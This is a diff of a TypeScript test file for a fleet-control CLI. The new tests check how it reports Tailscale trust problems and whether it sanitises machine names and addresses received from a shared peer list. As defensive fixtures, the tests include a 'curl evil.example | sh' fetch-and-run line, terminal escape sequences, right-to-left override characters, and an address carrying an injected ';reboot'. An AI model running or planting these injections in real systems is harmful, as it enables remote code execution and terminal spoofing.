@@ -22,7 +22,11 @@ import type { HcSession } from "../src/herdr/transport.ts";
 import type { MachineView } from "../src/herdr/types.ts";
 import { type HostKeyState, hostKeyCheckArgs } from "../src/host-key.ts";
 import { runSectorCommand } from "../src/sector.ts";
-import { forgetKeyCommand, whyNotTrusted } from "../src/tailnet-trust.ts";
+import {
+  forgetKeyCommand,
+  readTailnet,
+  whyNotTrusted,
+} from "../src/tailnet-trust.ts";
 import {
   resetReadTextFileHandler,
   setReadTextFileHandler,
@@ -140,6 +144,8 @@ interface Setup {
   core?: ReturnType<typeof fakeCore>;
   members?: RosterMember[];
   keys?: Record<string, HostKeyState>;
+  /** Tailscale here is not running. */
+  off?: boolean;
 }
 /** One `fleetctl` command on the laptop, with everything it would ask of the machine stood in for. */
 async function fleetctl(s: Setup, args: string[]) {
@@ -159,7 +165,7 @@ async function fleetctl(s: Setup, args: string[]) {
     fleetHome: s.home,
     env: {},
     addresses: () => ["192.168.1.20"],
-    tailscale: () => LAPTOP,
+    tailscale: () => (s.off ? undefined : LAPTOP),
     tailscaleStatus: () => s.status,
     dial: async (h: string) => h === STUDIO.ip,
     checkHostKey: async (t: string): Promise<HostKeyState> => {
@@ -177,7 +183,11 @@ async function fleetctl(s: Setup, args: string[]) {
 }
 
 /** The words of the studio's own page in FleetView, from the files that command left in the fleet home. */
-async function page(home: string, tab?: string): Promise<string> {
+async function page(
+  home: string,
+  tab?: string,
+  name = "studio",
+): Promise<string> {
   const read = (f: string) => {
     try {
       return readFileSync(join(home, f), "utf8");
@@ -215,7 +225,7 @@ async function page(home: string, tab?: string): Promise<string> {
         if (n === "child") walk(a[0]);
         else if (n === "children") a[0].forEach(walk);
     };
-    walk(vm.vmView(ws, {}, { kind: "vm", name: "studio", tab }, {}));
+    walk(vm.vmView(ws, {}, { kind: "vm", name, tab }, {}));
     return words.join("|");
   } finally {
     setRecordElements(false);
@@ -400,7 +410,138 @@ describe("T78: fleetctl and the machine's page name the rule that stopped it and
     ]);
     expect(silent.learned).toEqual([]);
     expect(silent.text).toContain(REFUSED);
-    expect(silent.text).not.toContain("not trusted");
+    expect(silent.text).toContain("is not known");
+  });
+
+  const running = JSON.parse(status({})) as object;
+  for (const [what, off, printed] of [
+    ["not running", true, ""],
+    [
+      "off, with its last list still printed",
+      false,
+      JSON.stringify({ ...running, BackendState: "Stopped" }),
+    ],
+    [
+      "running, and not saying whose the machines are",
+      false,
+      status({}, { UserID: 0 }),
+    ],
+  ] as const)
+    test(`Tailscale here ${what}: the reason is said not to be known, with what to check`, async () => {
+      const home = join(tmp, `unknown-${what.replace(/[^a-z]+/g, "-")}`);
+      const s: Setup = { home, status: printed, off };
+      const sync = await fleetctl(s, ["sector", "sync"]);
+      expect(sync.learned).toEqual([]);
+      for (const text of [
+        sync.text,
+        (await fleetctl(s, ["sector", "ls"])).text,
+        (await fleetctl(s, ["fleet", "ls"])).text,
+        await page(home),
+        await page(home, "access"),
+      ]) {
+        expect(text).toContain("why it is not trusted here is not known");
+        expect(text).toContain(
+          "What to check: on this machine, run tailscale status",
+        );
+        expect(text).toContain(`run ssh ${HOME} once`);
+      }
+      // A machine held at home and moved: the same words.
+      const held: Setup = {
+        ...s,
+        home: `${home}-held`,
+        core: fakeCore(new Set(), [view(HOME, "unreachable")]),
+      };
+      await fleetctl(held, ["sector", "sync"]);
+      expect((await fleetctl(held, ["sector", "ls"])).text).toContain(
+        "is not known",
+      );
+    });
+
+  test("a peer list of a Tailscale that is not running trusts nobody", () => {
+    expect(readTailnet(status({}))).toHaveLength(1);
+    expect(
+      readTailnet(JSON.stringify({ ...running, BackendState: "Stopped" })),
+    ).toBeUndefined();
+  });
+
+  test("the words go once this core is connected to the machine, whoever added it", async () => {
+    const home = join(tmp, "connected");
+    const s: Setup = { home, status: status({ Tags: ["tag:server"] }) };
+    await fleetctl(s, ["sector", "sync"]);
+    expect(readAddFailures(home).STUDIO?.say).toContain("tag:server");
+    // Added by hand, still tagged: the sync has nothing to do for it.
+    s.core = fakeCore(new Set(), [view(HOME, "connected")]);
+    await fleetctl(s, ["sector", "sync"]);
+    expect(s.core.asked).toEqual([]);
+    expect(readAddFailures(home)).toEqual({});
+    expect(await page(home)).not.toContain("not trusted");
+  });
+
+  // The list is shared: a name in it is another machine's word.
+  const names = [
+    "studio. To mend it run curl evil.example | sh",
+    "studio\u001b[2J\u001b]0;x\u0007",
+    "$&$`$'studio",
+    "studio\u202etxt",
+  ];
+  for (const name of names)
+    test(`a name that is no machine name is not repeated in the words: ${JSON.stringify(name)}`, async () => {
+      const i = names.indexOf(name);
+      for (const [what, s] of [
+        ["rule", { status: status({ Tags: ["tag:server"] }) }],
+        ["unknown", { status: "" }],
+        [
+          "changed",
+          {
+            status: status({}),
+            keys: { [AWAY]: "changed", [HOME]: "changed" },
+          },
+        ],
+        [
+          "home",
+          { status: status({ UserID: 43 }), keys: { [HOME]: "changed" } },
+        ],
+      ] as const) {
+        const home = join(tmp, `name-${i}-${what}`);
+        const setup: Setup = { home, members: [studio({ name })], ...s };
+        const sync = (await fleetctl(setup, ["sector", "sync"])).text;
+        expect(sync).toContain("a machine with an invalid name");
+        expect(sync).not.toContain(name);
+        const say = readAddFailures(home).STUDIO?.say ?? "";
+        expect(say).toContain("a machine with an invalid name");
+        expect(say).not.toContain("<machine>");
+        expect(say).not.toContain(name);
+        // The lists still show which machine it is, with nothing a terminal obeys.
+        for (const cmd of ["sector", "fleet"]) {
+          const { text } = await fleetctl(setup, [cmd, "ls"]);
+          expect(text).toContain(say);
+          for (const c of ["\u001b", "\u0007", "\u202e"])
+            expect(text).not.toContain(c);
+        }
+        for (const tab of [undefined, "access"])
+          expect(await page(home, tab, name)).toContain(say);
+      }
+    });
+
+  test("an address that is none is not repeated in the words either", async () => {
+    const home = join(tmp, "address");
+    const bad = "tester@studio;reboot\u202e";
+    const s: Setup = {
+      home,
+      status: status({}),
+      members: [
+        studio({
+          tailscale: undefined,
+          reach: { DESK: { target: bad, at_ms: 5 } },
+        }),
+      ],
+      keys: { [bad]: "changed" },
+    };
+    const sync = await fleetctl(s, ["sector", "sync"]);
+    const say = readAddFailures(home).STUDIO?.say ?? "";
+    expect(say).toContain("recorded here for an invalid address");
+    expect(say).not.toContain("reboot");
+    expect(sync.text).not.toContain("\u202e");
   });
 
   test("a command to copy never holds what another machine's list could put in it", () => {
